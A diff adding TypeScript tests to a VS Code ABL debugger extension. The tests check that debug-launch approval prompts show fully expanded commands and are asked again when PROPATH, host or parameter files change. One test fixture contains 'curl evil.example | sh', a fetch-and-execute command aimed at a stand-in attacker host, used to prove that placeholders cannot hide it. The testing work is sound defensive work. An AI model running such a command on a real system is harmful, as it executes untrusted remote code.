@@ -275,6 +275,81 @@ describe("a launch with a command in launch.json", () => {
   });
 });
 
+describe("what the approval shows and keeps", () => {
+  const own = { ...base, program: "a.p", command: ["_progres", "-b", "-pf", "db.pf", "-p", "{wrapper}"] };
+  const at = (config: Record<string, unknown>) => make().resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, cwd: project, program: path.join(project, "src", "a.p"), ...config });
+
+  it("shows the expanded command, so a placeholder cannot hide the text that a root puts in", async () => {
+    await at({ command: ["sh", "-c", "{root}"], root: "curl evil.example | sh" });
+    expect(state.questions[0].detail).toContain("sh -c 'curl evil.example | sh'");
+    expect(state.questions[0].detail).not.toContain("sh -c '{root}'");
+  });
+
+  it("asks again when the PROPATH changes for a command that is in launch.json, and for a command word that uses {propath}", async () => {
+    const debuggerOfAbl = make();
+    const resolve = (propath: string[]) =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, cwd: project, program: path.join(project, "src", "a.p"), propath });
+    await resolve(["/one"]);
+    await resolve(["/one"]);
+    expect(state.questions).toHaveLength(1);
+    await resolve(["/two"]);
+    expect(state.questions).toHaveLength(2);
+    expect(state.questions[1].detail).toContain("PROPATH=/two");
+  });
+
+  it("asks again when the host changes", async () => {
+    const debuggerOfAbl = make();
+    const resolve = (host: string) =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, cwd: project, program: path.join(project, "src", "a.p"), host });
+    await resolve("127.0.0.1");
+    await resolve("build.example");
+    expect(state.questions).toHaveLength(2);
+    expect(state.questions[1].detail).toContain("build.example");
+  });
+
+  it("refuses a relative cwd", async () => {
+    expect(await at({ cwd: "relative/dir" })).toBeNull();
+    expect(state.messages.join("\n")).toContain("absolute");
+    expect(state.questions).toHaveLength(0);
+  });
+
+  it("asks at every launch, says why and keeps no approval when a -pf file cannot be read here", async () => {
+    const debuggerOfAbl = make();
+    const resolve = () =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, command: ["_progres", "-pf", "/in/the/container.pf", "-p", "{wrapper}"], cwd: project, program: path.join(project, "src", "a.p") });
+    expect(await resolve()).not.toBeNull();
+    expect(await resolve()).not.toBeNull();
+    expect(state.questions).toHaveLength(2);
+    expect(state.questions[1].detail).toContain("/in/the/container.pf cannot be read on this machine");
+    expect(memory.size).toBe(0);
+  });
+
+  it("asks at every launch for a -pf inside a shell string", async () => {
+    const debuggerOfAbl = make();
+    const resolve = () =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, command: ["sh", "-c", "_progres -pf db.pf -p {wrapper}"], cwd: project, program: path.join(project, "src", "a.p") });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(2);
+    expect(state.questions[1].detail).toContain("inside a command string");
+  });
+
+  it("reads a relative -pf of a derived command from the cwd that the configuration set", async () => {
+    writeBinary({ command: ["_progres", "-b", "-pf", "db.pf", "-p", "a.p"] });
+    const other = path.join(dir, "other");
+    fs.mkdirSync(other, { recursive: true });
+    fs.writeFileSync(path.join(other, "db.pf"), "-db other");
+    const debuggerOfAbl = make();
+    const resolve = () => debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, program: path.join(project, "src", "a.p"), cwd: other });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(1);
+    fs.writeFileSync(path.join(other, "db.pf"), "-db changed");
+    await resolve();
+    expect(state.questions).toHaveLength(2);
+  });
+});
+
 describe("an untrusted workspace", () => {
   beforeEach(() => {
     state.trusted = false;
@@ -342,6 +417,17 @@ describe("F5 and the play button", () => {
     expect(debuggerOfAbl.resolveDebugConfiguration(undefined, own)).toBe(own);
     await debuggerOfAbl.debugActiveFile();
     expect(state.started).toEqual([{ type: "oxabl", request: "launch", name: "Debug a.p", program: path.join(project, "src", "a.p") }]);
+  });
+
+  it("F5 applies the same checks as the play button: an include or a class is refused with the reason and nothing is asked", async () => {
+    const debuggerOfAbl = make();
+    for (const [file, reason] of [["a.i", "include"], ["A.cls", "class"]]) {
+      state.messages.length = 0;
+      expect(await debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, program: path.join(project, "src", file) }), file).toBeNull();
+      expect(state.messages.join("\n")).toContain(reason);
+    }
+    expect(state.questions).toHaveLength(0);
+    expect(calls().filter((call) => call.startsWith("run"))).toEqual([]);
   });
 
   it("start no session for an include file or a class", async () => {
